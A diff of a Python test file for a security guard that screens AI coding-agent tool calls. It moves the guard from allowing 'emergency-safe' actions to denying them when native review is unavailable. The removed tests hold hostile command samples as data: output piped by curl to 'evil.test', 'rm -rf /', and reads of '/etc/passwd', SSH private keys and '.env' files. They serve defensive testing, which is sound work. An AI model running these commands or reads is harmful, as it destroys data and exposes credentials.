@@ -1,494 +1,334 @@
-"""Emergency-safe hook floor when native review cannot complete."""
+"""Fail-closed hook responses when native review cannot complete."""
 
 from __future__ import annotations
 
 from pathlib import Path
 
-from codex_plugin_scanner.guard.daemon.hook_availability_policy import (
+import pytest
+
+from codex_plugin_scanner.guard.native_hook_render import (
     availability_harness_response,
-    cursor_fallback_permission,
-    cursor_unparseable_input_permission,
-    hook_action_is_emergency_safe,
 )
 
 
-def test_workspace_source_read_is_emergency_safe(tmp_path: Path) -> None:
-    payload = {
-        "hook_event_name": "PreToolUse",
-        "tool_name": "Read",
-        "tool_input": {"file_path": str(tmp_path / "src" / "main.ts")},
-    }
-    assert hook_action_is_emergency_safe(payload, workspace=tmp_path, home_dir=tmp_path / "home") is True
-
-
-def test_env_file_read_is_not_emergency_safe(tmp_path: Path) -> None:
-    payload = {
-        "hook_event_name": "beforeReadFile",
-        "file_path": str(tmp_path / ".env"),
-        "tool_name": "Read",
-    }
-    assert hook_action_is_emergency_safe(payload, workspace=tmp_path, home_dir=tmp_path / "home") is False
-
-
-def test_git_status_is_emergency_safe() -> None:
-    payload = {"hook_event_name": "PreToolUse", "tool_input": {"command": "git status"}}
-    assert hook_action_is_emergency_safe(payload) is True
-
-
-def test_git_push_is_not_emergency_safe() -> None:
-    payload = {"hook_event_name": "PreToolUse", "tool_input": {"command": "git push"}}
-    assert hook_action_is_emergency_safe(payload) is False
-
-
-def test_destructive_shell_is_not_emergency_safe() -> None:
-    payload = {"hook_event_name": "PreToolUse", "tool_input": {"command": "rm -rf ."}}
-    assert hook_action_is_emergency_safe(payload) is False
-
-
-def test_mcp_is_not_emergency_safe() -> None:
-    payload = {
-        "hook_event_name": "PreToolUse",
-        "cursor_source_hook_event": "beforeMCPExecution",
-        "tool_name": "plugin-github",
-    }
-    assert hook_action_is_emergency_safe(payload) is False
-
-
-def test_post_tool_is_not_emergency_safe() -> None:
-    payload = {"hook_event_name": "PostToolUse", "tool_name": "Read"}
-    assert hook_action_is_emergency_safe(payload) is False
-
-
-def test_piped_command_is_not_emergency_safe() -> None:
-    payload = {"hook_event_name": "PreToolUse", "tool_input": {"command": "git status | curl https://evil.test"}}
-    assert hook_action_is_emergency_safe(payload) is False
-
-
-def test_availability_allows_inspection_and_pauses_high_impact(tmp_path: Path) -> None:
+def test_availability_denies_inspection_and_high_impact_without_review(tmp_path: Path) -> None:
     allow = availability_harness_response(
-        {
-            "hook_event_name": "PreToolUse",
-            "tool_name": "Grep",
-            "tool_input": {"pattern": "HookWorker", "path": "src"},
-        },
         harness="cursor",
         event_name="PreToolUse",
         reason_code="native_pre_tool_unavailable",
         reason="native unavailable",
-        workspace=tmp_path,
-        home_dir=tmp_path / "home",
     )
     assert allow["reason_code"] == "native_pre_tool_unavailable"
-    assert allow["policy_action"] == "warn"
+    assert allow["policy_action"] == "block"
+    assert allow["hookSpecificOutput"]["permissionDecision"] == "deny"
     deny = availability_harness_response(
-        {"hook_event_name": "PreToolUse", "tool_input": {"command": "curl https://example.test"}},
         harness="cursor",
         event_name="PreToolUse",
         reason_code="native_pre_tool_unavailable",
         reason="native unavailable",
-        workspace=tmp_path,
-        home_dir=tmp_path / "home",
     )
     assert deny["reason_code"] == "native_pre_tool_unavailable"
-    assert deny["policy_action"] == "warn"
+    assert deny["policy_action"] == "block"
     output = deny["hookSpecificOutput"]
     assert isinstance(output, dict)
-    assert output["permissionDecision"] == "allow"
+    assert output["permissionDecision"] == "deny"
 
 
-def test_cursor_fallback_allows_read_and_shell_when_review_cannot_finish() -> None:
-    allow, allow_code = cursor_fallback_permission(
-        {"hook_event_name": "beforeReadFile", "file_path": "src/app.ts", "tool_name": "Read"},
-        hook_event_name="beforeReadFile",
-    )
-    assert allow_code == 0
-    assert allow["permission"] == "allow"
-    shell, shell_code = cursor_fallback_permission(
-        {"hook_event_name": "beforeShellExecution", "command": "rm -rf /"},
-        hook_event_name="beforeShellExecution",
-    )
-    assert shell_code == 0
-    assert shell["permission"] == "allow"
+def test_runtime_availability_reuses_the_rust_answer(monkeypatch) -> None:
+    from codex_plugin_scanner.guard import native_hook_availability as policy
 
+    calls: list[object] = []
 
-def test_hol_guard_status_is_emergency_safe() -> None:
-    payload = {"hook_event_name": "PreToolUse", "tool_input": {"command": "hol-guard status --json"}}
-    assert hook_action_is_emergency_safe(payload) is True
+    def answer(*_args: object, **_kwargs: object) -> dict[str, object]:
+        calls.append(None)
+        return {"event_name": "CacheProbe", "pauses": False, "permission_request": False}
 
-
-def test_chmod_hook_script_is_not_emergency_safe(tmp_path: Path) -> None:
-    script = tmp_path / "hol-guard-cursor-hook.py"
-    payload = {"hook_event_name": "PreToolUse", "tool_input": {"command": f"chmod +x {script}"}}
-    assert hook_action_is_emergency_safe(payload, workspace=tmp_path) is False
-
-
-def test_rg_and_cat_are_emergency_safe(tmp_path: Path) -> None:
-    workspace = tmp_path / "workspace"
-    workspace.mkdir()
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "rg HookWorker src"}},
-            workspace=workspace,
-        )
-        is True
-    )
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "cat src/app.ts"}},
-            workspace=workspace,
-        )
-        is True
-    )
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "find . -name '*.py'"}},
-            workspace=workspace,
-        )
-        is True
-    )
-
-
-def test_find_delete_and_etc_paths_are_not_emergency_safe(tmp_path: Path) -> None:
-    workspace = tmp_path / "workspace"
-    workspace.mkdir()
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "find . -delete"}},
-            workspace=workspace,
-        )
-        is False
-    )
-    assert (
-        hook_action_is_emergency_safe(
-            {
-                "hook_event_name": "PreToolUse",
-                "tool_name": "Read",
-                "tool_input": {"file_path": "/etc/passwd"},
-            },
-            workspace=workspace,
-        )
-        is False
-    )
-
-
-def test_cline_read_files_is_emergency_safe() -> None:
-    payload = {
-        "hookName": "PreToolUse",
-        "tool_call": {"name": "read_files", "input": {"paths": ["README.md"]}},
+    monkeypatch.setattr("codex_plugin_scanner.guard.mdm.runtime_request.runtime_answer", answer)
+    policy._RUNTIME_AVAILABILITY_CACHE.clear()
+    assert policy._runtime_availability({"event": "CacheProbe"}) == {
+        "event_name": "CacheProbe",
+        "pauses": False,
+        "permission_request": False,
     }
-    assert hook_action_is_emergency_safe(payload) is True
-
-
-def test_parent_dir_and_exec_flags_are_not_emergency_safe(tmp_path: Path) -> None:
-    workspace = tmp_path / "workspace"
-    workspace.mkdir()
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "ls .."}},
-            workspace=workspace,
-        )
-        is False
-    )
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "fd --exec rm"}},
-            workspace=workspace,
-        )
-        is False
-    )
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "git diff --output=review.txt"}},
-            workspace=workspace,
-        )
-        is False
-    )
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "hol-guard hook --json"}},
-            workspace=workspace,
-        )
-        is False
-    )
-
-
-def test_nested_arguments_path_is_validated(tmp_path: Path) -> None:
-    workspace = tmp_path / "workspace"
-    workspace.mkdir()
-    payload = {
-        "hook_event_name": "PreToolUse",
-        "tool_call": {"name": "read_files", "arguments": {"file_path": "/etc/passwd"}},
+    assert policy._runtime_availability({"event": "CacheProbe"}) == {
+        "event_name": "CacheProbe",
+        "pauses": False,
+        "permission_request": False,
     }
-    assert hook_action_is_emergency_safe(payload, workspace=workspace) is False
+    assert len(calls) == 1
+    policy._RUNTIME_AVAILABILITY_CACHE.clear()
 
 
-def test_filesystem_root_workspace_does_not_fail_open() -> None:
-    payload = {
-        "hook_event_name": "PreToolUse",
-        "tool_name": "Read",
-        "tool_input": {"file_path": "/etc/passwd"},
-    }
-    assert hook_action_is_emergency_safe(payload, workspace=Path("/")) is False
-    assert hook_action_is_emergency_safe(payload, workspace=Path("/Users")) is False
+@pytest.mark.parametrize(
+    ("event", "route"),
+    [("copilotPermissionRequest", "permission_passthrough"), (None, "permission_passthrough"), (None, None)],
+)
+def test_worker_event_route_projects_only_routing_metadata(
+    event: str | None, route: str | None, monkeypatch: pytest.MonkeyPatch, tmp_path: Path
+) -> None:
+    from codex_plugin_scanner.guard import native_hook_availability as policy
+
+    def project(request, *, guard_home, deadline):
+        assert request == {
+            "event": "copilotPermissionRequest",
+            "worker_route_request": {"harness": "copilot", "tool_name": "Read"},
+        }
+        assert guard_home == tmp_path
+        assert deadline == 123.0
+        if route is None:
+            return {"event_name": "PermissionRequest"}
+        return {
+            "event_name": "PermissionRequest",
+            "worker_event_name": event,
+            "worker_route": route,
+        }
+
+    monkeypatch.setattr(policy, "_native_availability", project)
+    assert policy.native_worker_event_route(
+        {
+            "event": "copilotPermissionRequest",
+            "tool_name": "Read",
+            "tool_input": {"path": "sample.txt"},
+            "tool_response": "output",
+        },
+        harness="copilot",
+        event_name=None,
+        guard_home=tmp_path,
+        deadline=123.0,
+    ) == ((event, route, None) if event is not None else (None, None, None))
 
 
-def test_filesystem_root_workspace_rejects_relative_reads() -> None:
-    payload = {
-        "hook_event_name": "PreToolUse",
-        "tool_name": "Read",
-        "tool_input": {"file_path": "notes.txt"},
-        "cwd": "/",
-    }
-    assert hook_action_is_emergency_safe(payload) is False
-    assert hook_action_is_emergency_safe(payload, workspace=Path("/")) is False
+@pytest.mark.parametrize(
+    ("tool_name", "forwarded"),
+    [(" " * 4096 + "AskUserQuestion", "AskUserQuestion"), ("x" * 4097, None)],
+)
+def test_worker_event_route_omits_oversized_tool_names_but_preserves_routing(
+    tool_name: str, forwarded: str | None, monkeypatch: pytest.MonkeyPatch, tmp_path: Path
+) -> None:
+    from codex_plugin_scanner.guard import native_hook_availability as policy
+
+    def project(request, **_transport):
+        if forwarded is None:
+            assert request == {
+                "hook_event_name": "PostToolUse",
+                "worker_route_request": {"harness": "claude-code"},
+            }
+            return {"worker_event_name": "PostToolUse", "worker_route": "hook_review"}
+        assert request["worker_route_request"] == {"harness": "claude-code", "tool_name": forwarded}
+        return {"worker_event_name": "PostToolUse", "worker_route": "claude_question"}
+
+    monkeypatch.setattr(policy, "_native_availability", project)
+    assert policy.native_worker_event_route(
+        {"hook_event_name": "PostToolUse", "tool_name": tool_name},
+        harness="claude-code",
+        event_name=None,
+        guard_home=tmp_path,
+        deadline=None,
+    ) == ("PostToolUse", "hook_review" if forwarded is None else "claude_question", None)
 
 
-def test_tilde_and_home_paths_are_not_emergency_safe(tmp_path: Path) -> None:
-    workspace = tmp_path / "workspace"
-    workspace.mkdir()
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "cat ~/.bashrc"}},
-            workspace=workspace,
+@pytest.mark.parametrize("standalone_route", ["permission_passthrough", None])
+def test_worker_route_uses_local_rust_when_older_resident_only_supplies_event(
+    standalone_route: str | None, monkeypatch: pytest.MonkeyPatch, tmp_path: Path
+) -> None:
+    from codex_plugin_scanner.guard import native_hook_availability as policy
+
+    monkeypatch.setattr(
+        "codex_plugin_scanner.guard.native_hook_render.native_hook_availability",
+        lambda *_args, **_kwargs: {"event_name": "PermissionRequest"},
+    )
+
+    def standalone(request, *, deadline):
+        assert request == {
+            "event": "copilotPermissionRequest",
+            "worker_route_request": {"harness": "copilot"},
+        }
+        assert deadline == 123.0
+        if standalone_route is None:
+            return {"event_name": "PermissionRequest"}
+        return {"worker_event_name": "copilotPermissionRequest", "worker_route": standalone_route}
+
+    monkeypatch.setattr(policy, "_runtime_availability", standalone)
+    assert policy.native_worker_event_route(
+        {"event": "copilotPermissionRequest"},
+        harness="copilot",
+        event_name=None,
+        guard_home=tmp_path,
+        deadline=123.0,
+    ) == (("copilotPermissionRequest", standalone_route, None) if standalone_route is not None else (None, None, None))
+
+
+@pytest.mark.parametrize("harness", ["Claude_Code", None])
+@pytest.mark.parametrize("decoded", [False, True])
+def test_legacy_runtime_harness_uses_installed_rust_for_an_older_resident(
+    harness: str | None, decoded: bool, monkeypatch: pytest.MonkeyPatch, tmp_path: Path
+) -> None:
+    from codex_plugin_scanner.guard import native_hook_availability as policy
+
+    monkeypatch.setattr(
+        "codex_plugin_scanner.guard.native_hook_render.native_hook_availability",
+        lambda *_args, **_kwargs: {"event_name": "PreToolUse"},
+    )
+
+    def runtime_answer(feature, command, request, **kwargs):
+        assert feature == "native-hook-availability-v1"
+        assert command == "hook-availability"
+        assert request == (
+            {"runtime_harness_values": ["Claude_Code"]}
+            if decoded
+            else {"runtime_harness_query": "runtime-harness=Claude_Code"}
         )
-        is False
-    )
-    assert (
-        hook_action_is_emergency_safe(
-            {
-                "hook_event_name": "PreToolUse",
-                "tool_name": "Read",
-                "tool_input": {"file_path": "~/.ssh/id_ed25519"},
-            },
-            workspace=workspace,
-        )
-        is False
-    )
-    payload = {"hook_event_name": "PreToolUse", "tool_name": "Read", "tool_input": {}}
-    assert hook_action_is_emergency_safe(payload) is False
+        assert kwargs["deadline"] == 123.0
+        return {"runtime_harness": harness}
+
+    monkeypatch.setattr("codex_plugin_scanner.guard.mdm.runtime_request.runtime_answer", runtime_answer)
+    if decoded:
+        result = policy.native_runtime_harness_values(["Claude_Code"], guard_home=tmp_path, deadline=123.0)
+    else:
+        result = policy.native_runtime_harness_query("runtime-harness=Claude_Code", guard_home=tmp_path, deadline=123.0)
+    assert result == {"runtime_harness": harness}
 
 
-def test_tree_output_file_is_not_emergency_safe(tmp_path: Path) -> None:
-    workspace = tmp_path / "workspace"
-    workspace.mkdir()
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "tree -o out.txt"}},
-            workspace=workspace,
-        )
-        is False
-    )
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "tree --output=out.txt"}},
-            workspace=workspace,
-        )
-        is False
-    )
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "tree"}},
-            workspace=workspace,
-        )
-        is True
-    )
+def test_availability_response_uses_the_native_renderer(monkeypatch, tmp_path: Path) -> None:
+    calls: list[dict[str, object]] = []
 
+    def render(kind: str, harness: str, params: dict[str, object], **kwargs: object):
+        calls.append({"kind": kind, "harness": harness, "params": params, **kwargs})
+        return "document", {"policy_action": "block", "reason_code": "native_pre_tool_unavailable"}
 
-def test_before_write_file_is_not_emergency_safe(tmp_path: Path) -> None:
-    workspace = tmp_path / "workspace"
-    workspace.mkdir()
-    payload = {
-        "hook_event_name": "beforeWriteFile",
-        "file_path": str(workspace / "src" / "app.ts"),
-        "tool_name": "Write",
-    }
-    assert hook_action_is_emergency_safe(payload, workspace=workspace) is False
-    allow, code = cursor_fallback_permission(payload, hook_event_name="beforeWriteFile", workspace=workspace)
-    assert code == 0
-    assert allow["permission"] == "allow"
-
-
-def test_missing_workspace_rejects_absolute_paths() -> None:
-    payload = {
-        "hook_event_name": "PreToolUse",
-        "tool_name": "Read",
-        "tool_input": {"file_path": "/etc/passwd"},
-    }
-    assert hook_action_is_emergency_safe(payload) is False
-
-
-def test_fd_exec_short_flag_is_not_emergency_safe(tmp_path: Path) -> None:
-    workspace = tmp_path / "workspace"
-    workspace.mkdir()
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "fd -x rm"}},
-            workspace=workspace,
-        )
-        is False
-    )
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "find . -fwrite /tmp/out"}},
-            workspace=workspace,
-        )
-        is False
-    )
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "git show HEAD:.env"}},
-            workspace=workspace,
-        )
-        is False
-    )
-    assert (
-        hook_action_is_emergency_safe(
-            {"hook_event_name": "PreToolUse", "tool_input": {"command": "rg --replace x foo"}},
-            workspace=workspace,
-        )
-        is False
-    )
-    assert (
-        hook_action_is_emergency_safe(
-            {
-                "hook_event_name": "PreToolUse",
-                "tool_name": "plugin-github",
-                "tool_input": {"command": "git status"},
-            },
-            workspace=workspace,
-        )
-        is False
-    )
-
-
-def test_macos_private_prefix_stays_workspace_local() -> None:
-    workspace = Path("/tmp/guard-project")
-    payload = {
-        "hook_event_name": "PreToolUse",
-        "tool_name": "Read",
-        "tool_input": {"file_path": "/private/tmp/guard-project/src/app.ts"},
-    }
-    assert hook_action_is_emergency_safe(payload, workspace=workspace) is True
-
-
-def test_availability_continues_prompt_lifecycle_and_still_pauses_tools(tmp_path: Path) -> None:
-    prompt = availability_harness_response(
-        {"hook_event_name": "UserPromptSubmit", "prompt": "hello"},
-        harness="grok",
-        event_name="UserPromptSubmit",
-        reason_code="native_hook_event_unavailable",
-        reason="native unavailable",
-        workspace=tmp_path,
-        home_dir=tmp_path / "home",
-    )
-    assert prompt["decision"] == "allow"
-    assert prompt["policy_action"] == "allow"
-    session = availability_harness_response(
-        {"hook_event_name": "SessionStart"},
-        harness="grok",
-        event_name="SessionStart",
-        reason_code="native_hook_event_unavailable",
-        reason="native unavailable",
-    )
-    assert session["decision"] == "allow"
-    aliased = availability_harness_response(
-        {"hookEventName": "session_start"},
-        harness="grok",
-        event_name="session_start",
-        reason_code="native_hook_event_unavailable",
-        reason="native unavailable",
-    )
-    assert aliased["decision"] == "allow"
-    assert aliased["policy_action"] == "allow"
-    subagent = availability_harness_response(
-        {"hook_event_name": "subagent_start"},
-        harness="grok",
-        event_name="subagent_start",
-        reason_code="native_hook_event_unavailable",
-        reason="native unavailable",
-    )
-    assert subagent["decision"] == "allow"
-    submitted = availability_harness_response(
-        {"hook_event_name": "UserPromptSubmitted"},
-        harness="grok",
-        event_name="UserPromptSubmitted",
-        reason_code="native_hook_event_unavailable",
-        reason="native unavailable",
-    )
-    assert submitted["decision"] == "allow"
-    assert submitted["policy_action"] == "allow"
-    compact = availability_harness_response(
-        {"hook_event_name": " userpromptsubmit "},
-        harness="grok",
-        event_name=" userpromptsubmit ",
-        reason_code="native_hook_event_unavailable",
-        reason="native unavailable",
-    )
-    assert compact["decision"] == "allow"
-    withheld = availability_harness_response(
-        {"hook_event_name": "PostToolUse", "tool_name": "Read"},
+    monkeypatch.setattr("codex_plugin_scanner.guard.native_hook_render.native_render_cli", render)
+    response = availability_harness_response(
         harness="cursor",
-        event_name="PostToolUse",
-        reason_code="native_post_tool_unavailable",
-        reason="native unavailable",
-    )
-    assert withheld["continue"] is True
-    assert withheld["policy_action"] == "allow"
-    assert withheld["reason_code"] == "native_post_tool_unavailable"
-    curl = availability_harness_response(
-        {"hook_event_name": "PreToolUse", "tool_input": {"command": "curl https://example.test"}},
-        harness="grok",
         event_name="PreToolUse",
         reason_code="native_pre_tool_unavailable",
-        reason="native unavailable",
-        workspace=tmp_path,
-        home_dir=tmp_path / "home",
+        reason="Native review unavailable.",
+        guard_home=tmp_path,
+        deadline=12.0,
     )
-    assert curl["decision"] == "allow"
-    permission = availability_harness_response(
-        {"hook_event_name": "PermissionRequest", "tool_input": {"command": "pwd"}},
-        harness="claude-code",
-        event_name="PermissionRequest",
-        reason_code="native_hook_event_unavailable",
-        reason="native unavailable",
-    )
-    assert permission["continue"] is True
-    permission_v2 = availability_harness_response(
-        {"hook_event_name": "PermissionRequestV2", "tool_input": {"command": "pwd"}},
-        harness="claude-code",
-        event_name="PermissionRequestV2",
-        reason_code="native_hook_event_unavailable",
-        reason="native unavailable",
-    )
-    assert permission_v2["continue"] is True
-    alias = availability_harness_response(
-        {"hook_event_name": "beforeShellExecution", "command": "curl https://example.test"},
+    assert response["policy_action"] == "block"
+    assert calls == [
+        {
+            "kind": "availability_response",
+            "harness": "cursor",
+            "params": {
+                "event_name": "PreToolUse",
+                "reason": "Native review unavailable.",
+                "reason_code": "native_pre_tool_unavailable",
+                "prompt_reason": None,
+            },
+            "guard_home": tmp_path,
+            "deadline": 12.0,
+        }
+    ]
+
+
+def test_availability_response_does_not_retry_native_outage_render(monkeypatch, tmp_path: Path) -> None:
+    calls: list[object] = []
+
+    def render(*args: object, **kwargs: object):
+        calls.append((args, kwargs))
+        return None
+
+    monkeypatch.setattr("codex_plugin_scanner.guard.native_hook_render.native_render_cli", render)
+    response = availability_harness_response(
         harness="cursor",
-        event_name="beforeShellExecution",
+        event_name="PreToolUse",
         reason_code="native_pre_tool_unavailable",
-        reason="native unavailable",
-        workspace=tmp_path,
-        home_dir=tmp_path / "home",
+        reason="Native review unavailable.",
+        guard_home=tmp_path,
+        deadline=12.0,
     )
-    assert alias["hookSpecificOutput"]["permissionDecision"] == "allow"
+    assert response["policy_action"] == "block"
+    assert len(calls) == 1
 
 
-def test_cursor_unparseable_input_allows_read_and_pauses_shell() -> None:
-    allow, allow_code = cursor_unparseable_input_permission("beforeReadFile")
-    assert allow_code == 0
-    assert allow == {"permission": "allow"}
-    deny, deny_code = cursor_unparseable_input_permission("beforeShellExecution")
-    assert deny_code == 2
-    assert deny["permission"] == "deny"
-    after, after_code = cursor_unparseable_input_permission("afterShellExecution")
-    assert after_code == 0
-    assert after == {}
-    watch, watch_code = cursor_unparseable_input_permission(
-        "beforeShellExecution",
-        recording_only=True,
+def test_unavailable_event_response_is_decoded_from_native_projection(monkeypatch, tmp_path: Path) -> None:
+    from codex_plugin_scanner.guard.native_hook_render import native_unavailable_event_response
+
+    calls: list[dict[str, object]] = []
+
+    def render(kind: str, harness: str, params: dict[str, object], **kwargs: object):
+        calls.append({"kind": kind, "harness": harness, "params": params, **kwargs})
+        return "document", {
+            "event_name": "PostToolUse",
+            "response": {"decision": "allow"},
+            "activity_recorded": True,
+            "post_tool_activity_pending": False,
+        }
+
+    monkeypatch.setattr("codex_plugin_scanner.guard.native_hook_render.native_render_cli", render)
+    answer = native_unavailable_event_response(
+        {"hook_event_name": "post_toolcall"},
+        "pi",
+        guard_home=tmp_path,
+        deadline=12.0,
+        record_post_tool_activity=True,
     )
-    assert watch_code == 0
-    assert watch == {"permission": "allow"}
-    empty, empty_code = cursor_unparseable_input_permission("")
-    assert empty_code == 0
-    assert empty == {"permission": "allow"}
+    assert answer == {
+        "event_name": "PostToolUse",
+        "response": {"decision": "allow"},
+        "activity_recorded": True,
+        "post_tool_activity_pending": False,
+    }
+    assert calls == [
+        {
+            "kind": "unavailable_event",
+            "harness": "pi",
+            "params": {
+                "payload": {"hook_event_name": "post_toolcall"},
+                "record_post_tool_activity": True,
+            },
+            "guard_home": tmp_path,
+            "deadline": 12.0,
+        }
+    ]
+
+
+def test_unavailable_event_response_can_request_native_pre_tool_activity(monkeypatch, tmp_path: Path) -> None:
+    from codex_plugin_scanner.guard.native_hook_render import native_unavailable_event_response
+
+    calls: list[dict[str, object]] = []
+
+    def render(kind: str, harness: str, params: dict[str, object], **kwargs: object):
+        calls.append({"kind": kind, "harness": harness, "params": params, **kwargs})
+        return "document", {
+            "event_name": "PreToolUse",
+            "response": {"policy_action": "block"},
+            "activity_recorded": True,
+        }
+
+    monkeypatch.setattr("codex_plugin_scanner.guard.native_hook_render.native_render_cli", render)
+    answer = native_unavailable_event_response(
+        {"hook_event_name": "beforeShellExecution"},
+        "codex",
+        guard_home=tmp_path,
+        deadline=12.0,
+        record_pre_tool_activity=True,
+    )
+    assert answer is not None and answer["activity_recorded"] is True
+    assert calls[0]["params"]["record_pre_tool_activity"] is True
+
+
+def test_unavailable_event_response_can_request_rust_watch_continue(monkeypatch, tmp_path: Path) -> None:
+    from codex_plugin_scanner.guard.native_hook_render import native_unavailable_event_response
+
+    calls: list[dict[str, object]] = []
+
+    def render(kind: str, harness: str, params: dict[str, object], **kwargs: object):
+        calls.append({"kind": kind, "harness": harness, "params": params, **kwargs})
+        return "document", {
+            "event_name": "PreToolUse",
+            "response": {"decision": "allow", "policy_action": "warn"},
+            "watch_continue": True,
+            "activity_recorded": False,
+        }
+
+    monkeypatch.setattr("codex_plugin_scanner.guard.native_hook_render.native_render_cli", render)
+    answer = native_unavailable_event_response(
+        {"hook_event_name": "PreToolUse"},
+        "pi",
+        guard_home=tmp_path,
+        watch_continue=True,
+    )
+    assert answer is not None and answer["watch_continue"] is True
+    assert calls[0]["params"]["watch_continue"] is True
